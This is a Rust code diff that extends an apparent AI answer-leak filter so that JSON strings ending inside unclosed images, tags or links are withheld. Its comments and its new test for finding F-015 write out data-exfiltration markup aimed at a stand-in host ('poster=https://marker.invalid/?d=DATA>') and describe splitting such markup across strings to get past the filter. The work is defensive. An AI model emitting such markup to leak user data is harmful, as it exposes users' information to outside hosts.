@@ -31,7 +31,9 @@
 //! end the HTML block inside it and go on in Markdown), and what is left is checked again until nothing is found. A
 //! tag the answer ends in without its `>` is judged as if closed at the end
 //! (a renderer closes it with its own markup) and withheld to the end if it
-//! loads something or a quote in it is still open. In streams, an image, tag or link still open is
+//! loads something or a quote in it is still open; in a JSON answer (or tool arguments), whose
+//! strings an application may join, a string that ends inside one is withheld from where it
+//! begins. In streams, an image, tag or link still open is
 //! held back, and past 4 KiB goes out defused (`\![`, `&lt;img`), so its
 //! pieces never join again.
 //!
@@ -646,8 +648,10 @@ impl Leaks {
     /// application reads it: every string, object key and number of the
     /// decoded value. The JSON text hides what its decoding gives back
     /// (`\u003c` is `<`, an escaped quote ends no attribute value), so the
-    /// text check alone does not hold for it. Leaks are replaced in place;
-    /// with `block` the answer is refused. Logs and counts like
+    /// text check alone does not hold for it. The application may join its
+    /// strings, so a string that ends inside an image, tag or link is
+    /// withheld from where that begins (see `redact_piece`). Leaks are
+    /// replaced in place; with `block` the answer is refused. Logs and counts like
     /// [`check`](Self::check).
     pub(crate) fn check_json(
         &self,
@@ -736,10 +740,44 @@ impl Leaks {
         }
     }
 
+    /// A string of a JSON value, withheld like a text and then at its
+    /// edges, because the application may join it with the next one: one
+    /// that ends inside an image, tag, link or definition (`<video`, the
+    /// next string `poster=…>`) loses everything from where that begins,
+    /// as a stream holds it back; one that begins with a link that, after
+    /// a string ending in `!`, reads as an image to another host loses that
+    /// link.
+    fn redact_piece(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
+        let (mut out, mut kinds) = self.redact(text, personal);
+        if let Some((start, defuse)) = markup::open_construct(&out) {
+            // A last `!` or `]` alone stays (ordinary text); the link it
+            // could become part of is judged in the next string.
+            let harmless = defuse == markup::Defuse::Wait
+                && start + 1 == out.len()
+                && matches!(out.as_bytes()[start], b'!' | b']');
+            if !harmless {
+                out.replace_range(start.., "[WITHHELD_IMAGE]");
+                kinds.push("IMAGE".into());
+            }
+        }
+        if out.starts_with('[') {
+            let joined = format!("!{out}");
+            if let Some((r, _)) = self.find(&joined, personal).into_iter().find(|(r, label)| {
+                r.start == 0
+                    && label == "IMAGE"
+                    && (joined[..r.end].contains("](") || joined[..r.end].contains("]["))
+            }) {
+                out.replace_range(..r.end - 1, "[WITHHELD_IMAGE]");
+                kinds.push("IMAGE".into());
+            }
+        }
+        (out, kinds)
+    }
+
     fn redact_json(&self, value: &mut Value, personal: Option<&Redactor>, kinds: &mut Vec<String>) {
         match value {
             Value::String(s) => {
-                let (clean, found) = self.redact(s, personal);
+                let (clean, found) = self.redact_piece(s, personal);
                 if !found.is_empty() {
                     *s = clean;
                     kinds.extend(found);
@@ -753,7 +791,7 @@ impl Leaks {
             Value::Object(map) => {
                 for (key, mut item) in std::mem::take(map) {
                     self.redact_json(&mut item, personal, kinds);
-                    let (key, found) = self.redact(&key, personal);
+                    let (key, found) = self.redact_piece(&key, personal);
                     kinds.extend(found);
                     map.insert(key, item);
                 }
@@ -1061,6 +1099,68 @@ mod tests {
         let mut value = serde_json::json!({"n": 4111111111111111u64});
         let (verdict, n) = block.check_json(&mut value, Some(&Redactor::standard()), "m");
         assert!(verdict.is_err() && n == 1);
+    }
+
+    /// F-015: an application may join the strings of a JSON answer; a
+    /// string that ends inside a tag, image or link would then go on in
+    /// the next one (`<video` + `poster=…>`). It is withheld from where the
+    /// construct begins, as a stream holds it back; a string that begins a
+    /// link after one ending in `!` would make an image, and is withheld.
+    #[test]
+    fn json_strings_never_end_inside_markup() {
+        let l = leaks();
+        let mut value = serde_json::json!({
+            "lines": ["Here it is <video", "poster=https://marker.invalid/?d=DATA>"]
+        });
+        let (verdict, n) = l.check_json(&mut value, None, "m");
+        assert!(verdict.is_ok() && n == 1, "{value}");
+        let joined: String = value["lines"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|v| v.as_str().unwrap())
+            .collect::<Vec<_>>()
+            .join(" ");
+        assert!(!joined.contains("<video"), "{joined}");
+        assert!(
+            joined.starts_with("Here it is [WITHHELD_IMAGE]"),
+            "{joined}"
+        );
+        let block = Leaks::new(AnswerGuard::Block, vec![]);
+        let mut value =
+            serde_json::json!({"lines": ["… <video", "poster=https://marker.invalid/?d=DATA>"]});
+        assert!(block.check_json(&mut value, None, "m").0.is_err());
+        for open in [
+            "a ![x](https://marker.invalid/?d=",
+            "a [x](https://marker",
+            "a <img",
+            "a <",
+            "<b title=\"x",
+        ] {
+            let mut value = serde_json::json!([open, "rest"]);
+            let (_, n) = l.check_json(&mut value, None, "m");
+            assert!(n >= 1, "{open} -> {value}");
+            let first = value[0].as_str().unwrap();
+            assert!(first.ends_with("[WITHHELD_IMAGE]"), "{value}");
+            assert!(!first.contains("marker") && !first.contains('<'), "{value}");
+        }
+        let mut value = serde_json::json!(["Hello!", "[x](https://marker.invalid/?d=DATA)"]);
+        let (_, n) = l.check_json(&mut value, None, "m");
+        assert_eq!(n, 1, "{value}");
+        assert_eq!(value[0], "Hello!");
+        assert!(
+            !value[1].as_str().unwrap().contains("marker.invalid"),
+            "{value}"
+        );
+        // Whole constructs, plain text and links alone stay.
+        let mut value = serde_json::json!([
+            "a <b>c</b> ![x](/y.png) d!",
+            "see [docs](https://example.com)",
+            "a ] b"
+        ]);
+        let before = value.clone();
+        assert_eq!(l.check_json(&mut value, None, "m").1, 0);
+        assert_eq!(value, before);
     }
 
     #[test]
